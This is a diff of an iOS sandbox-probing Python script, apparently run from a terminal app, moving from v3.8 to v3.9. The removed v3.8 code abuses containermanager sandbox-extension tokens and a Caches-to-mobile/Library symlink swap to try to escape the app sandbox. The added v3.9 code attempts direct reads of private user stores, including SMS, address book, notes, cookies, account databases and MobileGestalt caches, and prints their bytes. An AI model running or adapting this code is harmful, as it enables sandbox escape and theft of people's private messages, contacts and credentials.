@@ -1,317 +1,144 @@
 #!/usr/bin/env python3
-"""mg_probe.py v3.8 — rename WITH token active + SystemGroup set_identifiers"""
-import ctypes, errno, os, sys
-try:
-    import plistlib
-except ImportError:
-    plistlib = None
+"""mg_probe.py v3.9 — ConfigurationFiles + mobile/Library direct file reads"""
+import errno, os
 
-LIB = "/private/var/mobile/Library"
-
-cm   = ctypes.CDLL('/usr/lib/system/libsystem_containermanager.dylib')
-xpc  = ctypes.CDLL('/usr/lib/system/libxpc.dylib')
-libc = ctypes.CDLL('libSystem.dylib')
-
-libc.sandbox_extension_consume.restype  = ctypes.c_int64
-libc.sandbox_extension_consume.argtypes = [ctypes.c_char_p]
-libc.sandbox_extension_release.restype  = ctypes.c_int
-libc.sandbox_extension_release.argtypes = [ctypes.c_int64]
-libc.free.argtypes                      = [ctypes.c_void_p]
-
-xpc.xpc_array_create.restype        = ctypes.c_void_p
-xpc.xpc_array_create.argtypes       = [ctypes.c_void_p, ctypes.c_size_t]
-xpc.xpc_string_create.restype       = ctypes.c_void_p
-xpc.xpc_string_create.argtypes      = [ctypes.c_char_p]
-xpc.xpc_array_append_value.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
-xpc.xpc_release.argtypes            = [ctypes.c_void_p]
-
-cm.container_query_create.restype                 = ctypes.c_void_p
-cm.container_query_create.argtypes                = []
-cm.container_query_set_class.argtypes             = [ctypes.c_void_p, ctypes.c_uint64]
-cm.container_query_set_group_identifiers.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
-cm.container_query_operation_set_part.argtypes    = [ctypes.c_void_p, ctypes.c_uint64]
-cm.container_query_operation_set_flags.argtypes   = [ctypes.c_void_p, ctypes.c_uint64]
-cm.container_query_get_single_result.restype      = ctypes.c_void_p
-cm.container_query_get_single_result.argtypes     = [ctypes.c_void_p]
-cm.container_query_free.argtypes                  = [ctypes.c_void_p]
-cm.container_object_get_path.restype              = ctypes.c_char_p
-cm.container_object_get_path.argtypes             = [ctypes.c_void_p]
-cm.container_copy_sandbox_token.restype           = ctypes.c_void_p
-cm.container_copy_sandbox_token.argtypes          = [ctypes.c_void_p]
-cm.container_object_free.argtypes                 = [ctypes.c_void_p]
-
-HAS_SET_IDS = hasattr(cm, 'container_query_set_identifiers')
-if HAS_SET_IDS:
-    cm.container_query_set_identifiers.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
-
-
-def q2(klass, ids=None, part=None, flags=None, use_ids=False):
-    qq = cm.container_query_create()
-    if not qq:
-        return None, None, "qq=NULL"
-    cm.container_query_set_class(qq, klass)
-    if ids is not None:
-        arr = xpc.xpc_array_create(None, 0)
-        for g in ids:
-            sv = xpc.xpc_string_create(g.encode())
-            xpc.xpc_array_append_value(arr, sv)
-            xpc.xpc_release(sv)
-        if use_ids and HAS_SET_IDS:
-            cm.container_query_set_identifiers(qq, arr)
-        else:
-            cm.container_query_set_group_identifiers(qq, arr)
-        xpc.xpc_release(arr)
-    if part is not None:
-        cm.container_query_operation_set_part(qq, part)
-    if flags is not None:
-        cm.container_query_operation_set_flags(qq, flags)
-    obj = cm.container_query_get_single_result(qq)
-    if not obj:
-        cm.container_query_free(qq)
-        return None, None, "NULL"
-    p = cm.container_object_get_path(obj)
-    t = cm.container_copy_sandbox_token(obj)
-    if p is None:
-        path = None
-    elif isinstance(p, bytes):
-        path = p.decode(errors="replace")
-    else:
-        path = ctypes.string_at(p).decode(errors="replace")
-    tok = None
-    if t:
-        try:
-            tok = ctypes.string_at(t).decode(errors="replace")
-        finally:
-            libc.free(t)
-    cm.container_object_free(obj)
-    cm.container_query_free(qq)
-    return path, tok, None
-
-
-def section(name):
-    print("\n" + "=" * 55, flush=True)
-    print(name, flush=True)
-    print("=" * 55, flush=True)
-
-
-def detect_bundle_id():
-    if plistlib is None:
-        return None
-    exe = sys.executable
-    cands = []
-    if exe and ".app/" in exe:
-        cands.append(exe[:exe.index(".app/") + 5] + "/Info.plist")
-    cands.append("/private/var/containers/Bundle/Application/62FC8EC8-08DD-4D88-9BC4-470BB5E57924/LibTerm.app/Info.plist")
-    for p in cands:
-        if os.path.exists(p):
-            try:
-                with open(p, "rb") as f:
-                    pl = plistlib.loads(f.read())
-                bid = pl.get("CFBundleIdentifier")
-                if bid:
-                    return bid
-            except Exception:
-                pass
-    return None
-
-
-def get_root():
-    cwd = os.getcwd()
-    for suffix in ["/Documents", "/Library", "/tmp"]:
-        if cwd.endswith(suffix):
-            return os.path.dirname(cwd)
-    return cwd
-
-
-print("=" * 60, flush=True)
-print("v3.8 — rename WITH token active + SystemGroup set_identifiers", flush=True)
-print("=" * 60, flush=True)
-
-bid = detect_bundle_id()
-print("bundle_id: %r" % bid, flush=True)
-if not bid:
-    sys.exit(1)
-
-root = get_root()
-print("root: %s" % root, flush=True)
-
-
-section("A. Acquire APP_DATA token")
-app_tok = None
-for flags in [0x900000001, 0x900000000]:
-    p, t, e = q2(2, [bid], part=0, flags=flags, use_ids=True)
-    tl = len(t) if t else 0
-    print("  flags=%s tok=%d path=%s" % (hex(flags), tl, p), flush=True)
-    if tl > 0 and app_tok is None:
-        app_tok = t
-        print("    ^ saved", flush=True)
-
-
-section("B. Rename Library/Caches WITH APP_DATA token active")
-caches = os.path.join(root, "Library", "Caches")
-bak = caches + ".probe_bak"
-
-# Clean state
-if os.path.islink(caches):
-    os.unlink(caches)
-if os.path.lexists(bak):
-    try:
-        if os.path.isdir(bak) and not os.path.islink(bak):
-            import shutil
-            shutil.rmtree(bak)
-        else:
-            os.unlink(bak)
-    except OSError:
-        pass
-
-h = -1
-if app_tok:
-    h = libc.sandbox_extension_consume(app_tok.encode())
-    print("  consume -> handle=%d" % h, flush=True)
-
-print("  caches exists=%s dir=%s" % (os.path.exists(caches), os.path.isdir(caches)), flush=True)
-try:
-    os.rename(caches, bak)
-    print("  ★★★ RENAME OK WITH TOKEN!", flush=True)
-    # Try symlink + query immediately
-    try:
-        os.symlink(LIB, caches)
-        print("  symlink installed", flush=True)
-        for part in [3, 0, 2]:
-            for flags in [0x8100000000, 0x900000001, 0x900000000]:
-                p, t, e = q2(2, [bid], part=part, flags=flags, use_ids=True)
-                tl = len(t) if t else 0
-                tp = [x for x in (t or "").split(";") if x.startswith("/")]
-                match = any(LIB in x for x in tp)
-                print("  part=%d flags=%s tok=%d path=%s%s" % (
-                    part, hex(flags), tl, p or "", " ★MATCH" if match else ""), flush=True)
-                if match:
-                    print("  ★★★ TOKEN FOR mobile/Library: %s" % t[:200], flush=True)
-                    h2 = libc.sandbox_extension_consume(t.encode())
-                    if h2 >= 0:
-                        print("  consumed h2=%d" % h2, flush=True)
-                        try:
-                            entries = os.listdir(LIB)
-                            print("  ★★★ mobile/Library LISTDIR: %d entries" % len(entries), flush=True)
-                            for e2 in entries[:10]:
-                                print("      - %s" % e2, flush=True)
-                        except OSError as e2:
-                            print("  listdir err: %d" % e2.errno, flush=True)
-                        libc.sandbox_extension_release(h2)
-    finally:
-        try:
-            if os.path.islink(caches):
-                os.unlink(caches)
-            if os.path.lexists(bak):
-                os.rename(bak, caches)
-            print("  restored", flush=True)
-        except OSError as e:
-            print("  restore err: %s" % e, flush=True)
-except OSError as e:
-    print("  RENAME FAIL errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
-
-if h >= 0:
-    libc.sandbox_extension_release(h)
-    print("  released %d" % h, flush=True)
-
-
-section("C. Rename fresh dir in Library (test if rename works at all)")
-testdir = os.path.join(root, "Library", ".probe_testdir")
-testbak = testdir + ".probe_bak"
-for p in [testdir, testbak]:
-    if os.path.isdir(p) and not os.path.islink(p):
-        try:
-            import shutil
-            shutil.rmtree(p)
-        except OSError:
-            pass
-    elif os.path.lexists(p):
-        try:
-            os.unlink(p)
-        except OSError:
-            pass
-
-try:
-    os.mkdir(testdir, 0o700)
-    print("  created %s" % testdir, flush=True)
-    try:
-        os.rename(testdir, testbak)
-        print("  ★ rename OK (fresh dir in Library is writable)", flush=True)
-        os.rename(testbak, testdir)
-    except OSError as e:
-        print("  rename FAIL errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
-except OSError as e:
-    print("  mkdir FAIL errno=%d (%s) — Library not writable" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
-
-# Cleanup
-for p in [testdir, testbak]:
-    try:
-        if os.path.isdir(p) and not os.path.islink(p):
-            import shutil
-            shutil.rmtree(p)
-        elif os.path.lexists(p):
-            os.unlink(p)
-    except OSError:
-        pass
-
-
-section("D. File-level write test in Library")
-testfile = os.path.join(root, "Library", ".probe_testfile")
-try:
-    with open(testfile, "wb") as f:
-        f.write(b"x")
-    print("  CREATE OK: %s" % testfile, flush=True)
-    os.unlink(testfile)
-except OSError as e:
-    print("  CREATE FAIL errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
-
-
-section("E. set_identifiers with SystemGroup identifiers")
-if HAS_SET_IDS:
-    for sg in ["systemgroup.com.apple.mobilegestaltcache",
-               "systemgroup.com.apple.configurationprofiles"]:
-        for klass in [8, 10, 2]:
-            for part in [0, 2, 3]:
-                for flags in [0x900000001, 0x900000000]:
-                    p, t, e = q2(klass, [sg], part=part, flags=flags, use_ids=True)
-                    if p or (t and len(t) > 0):
-                        print("  %s class=%d part=%d flags=%s tok=%d path=%s" % (
-                            sg, klass, part, hex(flags), len(t) if t else 0, p), flush=True)
-    print("  (empty output = no results)", flush=True)
-else:
-    print("  set_identifiers not available", flush=True)
-
-
-section("F. Other potentially readable paths")
-paths = [
-    ("/private/var/installd/Library/MobileInstallation", "MobileInstallation"),
-    ("/private/var/preferences", "preferences"),
-    ("/private/var/keychains", "keychains"),
-    ("/private/var/db/lockdown", "lockdown"),
-    ("/private/var/mobile/Media", "Media"),
-    ("/private/var/containers/Bundle/Application", "Bundle/Application"),
-    ("/private/var/containers/Shared/AppGroup", "Shared/AppGroup"),
+CF_CANDIDATES = [
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles/ConfigurationFiles",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/Caches",
+    "/private/var/mobile/Library/ConfigurationProfiles",
+    "/private/var/mobile/Library/ConfigurationProfiles/ConfigurationFiles",
+    "/private/var/db/ConfigurationProfiles",
+    "/private/var/db/ConfigurationProfiles/Store",
+    "/private/var/db/ConfigurationProfiles/Settings",
+    "/private/var/db/ConfigurationProfiles/Store/ConfigurationProfiles",
 ]
-for p, lbl in paths:
+
+MG_FILES = [
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/com.apple.MobileGestalt.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/com.apple.MobileGestalt.cache.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/com.apple.MobileGestaltOverrides.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/com.apple.MobileGestalt.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/MobileGestalt.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/com.apple.MobileGestaltOverrides.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/overrides.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/default.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/config.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/state.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/Configuration.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/Capabilities.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/MobileGestaltCapabilities.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/ConfigurationFiles/.com.apple.mobilegestalt.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Preferences/com.apple.MobileGestalt.plist",
+    "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Preferences/com.apple.mobilegestaltcache.plist",
+]
+
+LIBRARY_FILES = [
+    "/private/var/mobile/Library/Preferences/.GlobalPreferences.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.Preferences.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.springboard.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.mobilegestalt.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.wifi.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.MobileSMS.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.Safari.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.AppStore.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.Accounts.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.commcenter.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.imagent.plist",
+    "/private/var/mobile/Library/Preferences/com.apple.identityservicesd.plist",
+    "/private/var/mobile/Library/Caches/com.apple.SpringBoard/Cache.db",
+    "/private/var/mobile/Library/Caches/com.apple.mobilegestaltcache.plist",
+    "/private/var/mobile/Library/Caches/com.apple.Preferences/com.apple.Preferences.plist",
+    "/private/var/mobile/Library/Caches/com.apple.spotlight/Index.plist",
+    "/private/var/mobile/Library/Caches/lsd/com.apple.lsd.mapdb",
+    "/private/var/mobile/Library/SpringBoard/IconState.plist",
+    "/private/var/mobile/Library/SpringBoard/applicationstate.db",
+    "/private/var/mobile/Library/SMS/sms.db",
+    "/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb",
+    "/private/var/mobile/Library/Calendar/Calendar.sqlitedb",
+    "/private/var/mobile/Library/Notes/notes.sqlite",
+    "/private/var/mobile/Library/Cookies/Cookies.binarycookies",
+    "/private/var/mobile/Library/Accounts/Accounts3.sqlite",
+    "/private/var/mobile/Library/Accounts/Accounts3.sqlite-shm",
+    "/private/var/mobile/Library/UserConfigurationProfiles/PublicInfo/PublicEffectiveUserSettings.plist",
+    "/private/var/mobile/Library/UserConfigurationProfiles/EffectiveUserSettings.plist",
+]
+
+
+def probe(path):
     try:
-        st = os.stat(p)
-        info = "OK size=%d dir=%s" % (st.st_size, os.path.isdir(p))
-        if os.path.isdir(p):
-            try:
-                entries = os.listdir(p)
-                info += " entries=%d %s" % (len(entries), entries[:3])
-            except OSError as e:
-                info += " listdir_err=%d" % e.errno
-        print("  %-25s %s" % (lbl, info), flush=True)
+        st = os.stat(path)
+        size = st.st_size
+        is_dir = os.path.isdir(path)
     except OSError as e:
-        print("  %-25s STAT ERR errno=%d (%s)" % (lbl, e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
+        return (False, -1, False, False, e.errno)
+    if is_dir:
+        try:
+            entries = sorted(os.listdir(path))
+            return (True, size, True, True, entries)
+        except OSError as e:
+            return (True, size, True, False, e.errno)
+    try:
+        with open(path, "rb") as f:
+            data = f.read(64)
+        return (True, size, False, True, data)
+    except OSError as e:
+        return (True, size, False, False, e.errno)
 
 
-section("G. Cleanup check")
-for p, lbl in [(caches, "Library/Caches"), (caches + ".probe_bak", "Caches.bak"),
-               (testdir, "testdir"), (testbak, "testbak")]:
-    exists = os.path.lexists(p)
-    print("  %-15s exists=%s%s" % (lbl, exists,
-          (" symlink->" + os.readlink(p)) if os.path.islink(p) else ""), flush=True)
+print("=" * 72, flush=True)
+print("v3.9 — ConfigurationFiles + mobile/Library enumeration", flush=True)
+print("=" * 72, flush=True)
+
+print("\n[1] ConfigurationFiles candidates", flush=True)
+for p in CF_CANDIDATES:
+    ok, sz, is_dir, rok, info = probe(p)
+    if not ok:
+        print("  STAT-ERR %3d  %s" % (info, p), flush=True)
+    elif is_dir and not rok:
+        print("  STAT-OK  DIR  size=%-7d LIST-ERR %d  %s" % (sz, info, p), flush=True)
+    elif is_dir and rok:
+        print("  LIST-OK  DIR  size=%-7d entries=%d  %s" % (sz, len(info), p), flush=True)
+        for e in info[:30]:
+            print("      - %s" % e, flush=True)
+    else:
+        if rok:
+            print("  READ-OK  FILE size=%-7d %s" % (sz, p), flush=True)
+            print("      first 64: %r" % info, flush=True)
+        else:
+            print("  STAT-OK  FILE size=%-7d READ-ERR %d  %s" % (sz, info, p), flush=True)
+
+print("\n[2] MG cache files", flush=True)
+for p in MG_FILES:
+    ok, sz, is_dir, rok, info = probe(p)
+    base = os.path.basename(p)
+    parent = os.path.basename(os.path.dirname(p))
+    tag = "%s/%s" % (parent, base)
+    if not ok:
+        print("  STAT-ERR %3d  %s" % (info, tag), flush=True)
+    elif is_dir:
+        print("  DIR   LIST-%s  %s" % ("OK" if rok else "ERR %d" % info, tag), flush=True)
+    else:
+        if rok:
+            print("  READ-OK  size=%-7d %s" % (sz, tag), flush=True)
+            print("      bytes: %r" % info[:32], flush=True)
+        else:
+            print("  READ-ERR %3d  size=%-7d %s" % (info, sz, tag), flush=True)
+
+print("\n[3] mobile/Library direct file reads", flush=True)
+for p in LIBRARY_FILES:
+    ok, sz, is_dir, rok, info = probe(p)
+    if not ok:
+        print("  STAT-ERR %3d  %s" % (info, p), flush=True)
+    elif is_dir:
+        print("  DIR   LIST-%s  size=%-7d %s" % ("OK" if rok else "ERR %d" % info, sz, p), flush=True)
+    else:
+        if rok:
+            print("  READ-OK  size=%-7d %s" % (sz, p), flush=True)
+            print("      bytes: %r" % info[:32], flush=True)
+        else:
+            print("  READ-ERR %3d  size=%-7d %s" % (info, sz, p), flush=True)
 
 print("\n=== DONE ===", flush=True)
